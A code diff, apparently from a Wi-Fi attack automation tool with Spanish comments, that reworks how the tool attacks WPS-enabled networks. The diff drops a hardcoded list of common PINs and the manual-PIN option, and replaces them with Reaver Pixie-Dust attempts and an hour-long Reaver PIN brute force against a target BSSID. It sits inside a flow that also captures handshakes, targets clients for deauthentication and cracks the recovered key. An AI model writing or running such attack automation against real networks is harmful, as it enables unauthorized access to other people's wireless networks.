@@ -2400,53 +2400,38 @@ function captureRoundSeconds(key, fallback) {
 }
 /** Intentos WPS Linux desde config (`wps.pixieAuto`, `wps.pbcFirst`, `linux.*Seconds`). */
 function buildLinuxWpsAttempts(opts = {}) {
-  const manualPin = opts.manualPin || null;
   const shortPhase = !!opts.shortPhase;
   const wps = (window._appConfig && window._appConfig.wps) || {};
   const pixieAuto = wps.pixieAuto !== false;
   const pbcFirst = wps.pbcFirst !== false;
-  // PINs comunes a probar cuando no hay PIN manual (lista de PINs frecuentemente usados)
-  const commonPinList = ['12345670', '0000', '1234', '5678', 'admin', 'default', '123456', '99999999', '12345678'];
   const reaverSecs = shortPhase
     ? linuxSeconds('autoReaverSeconds', linuxSeconds('pixiewpsSeconds', 120))
     : linuxSeconds('reaverSeconds', 300);
-  const bullySecs = shortPhase
+  const bruteSecs = shortPhase
     ? linuxSeconds('autoReaverSeconds', linuxSeconds('pixiewpsSeconds', 120))
-    : linuxSeconds('bullySeconds', 300);
+    : linuxSeconds('wpsBruteforceSeconds', 3600);
   const attempts = [];
-  if (manualPin) {
-    if (pixieAuto) {
-      attempts.push({ tool: 'reaver', pin: manualPin, pixie: true, seconds: reaverSecs, label: `Reaver PIN manual ${manualPin} + Pixie` });
-    }
-    attempts.push({ tool: 'reaver', pin: manualPin, pixie: false, seconds: reaverSecs, label: `Reaver PIN manual ${manualPin}` });
-    if (!shortPhase) {
-      attempts.push({ tool: 'bully', pin: manualPin, pixie: false, seconds: bullySecs, label: `Bully PIN manual ${manualPin}` });
-    }
-  } else {
-    // Sin PIN manual: probar PINs comunes (lista de PINs frecuentemente utilizados)
-    commonPinList.forEach(pin => {
-      if (window._simpleStop) return;
-      if (pixieAuto) {
-        attempts.push({ tool: 'reaver', pin: pin, pixie: true, seconds: reaverSecs, label: `Reaver PIN común ${pin} + Pixie` });
-      }
-      attempts.push({ tool: 'reaver', pin: pin, pixie: false, seconds: reaverSecs, label: `Reaver PIN común ${pin}` });
-      if (!shortPhase) {
-        attempts.push({ tool: 'bully', pin: pin, pixie: false, seconds: bullySecs, label: `Bully PIN común ${pin}` });
-      }
-    });
+  // Sin PIN hardcodeado: Pixie offline (opcional, sin -p) y luego reaver
+  // en brute force (sin -p), que recorre el keyspace de uno en uno.
+  if (pixieAuto) {
+    attempts.push({ tool: 'reaver', pin: null, pixie: true, seconds: reaverSecs, label: 'Reaver Pixie (sin PIN)' });
   }
+  attempts.push({ tool: 'reaver', pin: null, pixie: false, seconds: bruteSecs, label: 'Reaver brute force (sin -p)' });
   return { attempts, pbcFirst, pixieAuto };
 }
 /**
- * Fase WPS en motor Linux. Devuelve `{ cracked: true }` solo si hay PSK (éxito E2E).
+ * Fase WPS en motor Linux. Devuelve `{ cracked: true }` solo si hay PSK;
+ * en caso contrario `{ cracked: false, attempts }` con los intentos ejecutados.
  */
 async function runLinuxWpsPhase({ bssid, ssid, ch, attempts, pbcFirst }) {
   if (pbcFirst) {
     log('[WPS] pbcFirst (config): reaver/bully en Linux no implementan PBC; se continúa con Pixie/PIN.', 'info');
   }
   let pinOnly = false;
+  let used = 0;
   for (const at of attempts) {
     if (window._simpleStop || pinOnly) break;
+    used++;
     const toolLabel = at.tool === 'bully' ? 'bully' : 'reaver';
     log(`[WPS] (Linux) ${toolLabel} ${at.label} contra ${ssid || bssid} CH${ch || '?'}…`, 'warn');
     updateProgress && updateProgress(10, `WPS Linux (${toolLabel}): ${at.label}…`);
@@ -2479,7 +2464,7 @@ async function runLinuxWpsPhase({ bssid, ssid, ch, attempts, pbcFirst }) {
       log(`[WPS] ${toolLabel} Linux fallo (${at.label}): ` + e, 'warn');
     }
   }
-  return { cracked: false };
+  return { cracked: false, attempts: used };
 }
 
 /** Args Tauri v2 para crack_plan_preview / crack_plan_run_bg (hash_file → hashFile). */
@@ -3718,7 +3703,7 @@ window.syncAttackModeUi = function () {
   if (label) {
     if (effectiveWps) {
       label.dataset.base = label.dataset.base || label.textContent || '';
-      label.textContent = 'Red WPS: se atacará con reaver (Pixie/PIN). Puedes poner PIN manual.';
+      label.textContent = 'Red WPS: se atacará con reaver (Pixie sin PIN + brute force). El PIN de mx-pin se ignora.';
     } else if (label.dataset.base) {
       label.textContent = label.dataset.base;
     }
@@ -3735,7 +3720,7 @@ document.addEventListener('DOMContentLoaded', () => {
   window.syncAttackModeUi && window.syncAttackModeUi();
 });
 
-// 1.0.153: helpers para el flujo Auto (WPS con PIN manual + deteccion de
+// 1.0.153: helpers para el flujo Auto (detección de
 // clientes para deauth dirigido). Antes `wpsIsKnownActive`/`wpsIsLocked` no
 // existian (typeof -> false) y la fase WPS de Auto nunca se lanzaba.
 const MAC_CLIENT_RE = /^([0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}$/;
@@ -3890,11 +3875,10 @@ window.simpleAttack = async function () {
     }
 
     const pinRaw = valOrEmpty(($('mx-pin') || {}).value || '');
-    const manualPin = /^\d{7,8}$/.test(pinRaw) ? pinRaw : null;
-    if (pinRaw && !manualPin) log('[WPS] PIN de mx-pin invalido (7 u 8 digitos); se ignora.', 'warn');
+    if (pinRaw) log('[WPS] Se ignora el PIN de mx-pin en Auto (fase sin -p).', 'info');
 
     const runWpsSequence = async (shortPhase) => {
-      const { attempts, pbcFirst } = buildLinuxWpsAttempts({ manualPin, shortPhase });
+      const { attempts, pbcFirst } = buildLinuxWpsAttempts({ shortPhase });
       return runLinuxWpsPhase({ bssid, ssid, ch, attempts, pbcFirst });
     };
 
@@ -3906,12 +3890,7 @@ window.simpleAttack = async function () {
         const pre = await runWpsSequence(false);
         if (pre.cracked) { cracked = true; return; }
         if (window._simpleStop) return;
-        log('[WPS] Fase WPS sin PSK; continúa captura handshake + crack.', 'warn');
-      } else if (manualPin) {
-        log('[WPS] PIN manual: fase WPS antes de handshake.', 'info');
-        const pre = await runWpsSequence(true);
-        if (pre.cracked) { cracked = true; return; }
-        if (window._simpleStop) return;
+        log(`[WPS] Fase WPS sin PSK tras ${pre.attempts ?? 0} intento(s); continúa captura handshake + crack.`, 'warn');
       } else {
         log('[WPS] Sin WPS activo (o no medido/bloqueado): se va directo a captura handshake.', 'info');
       }
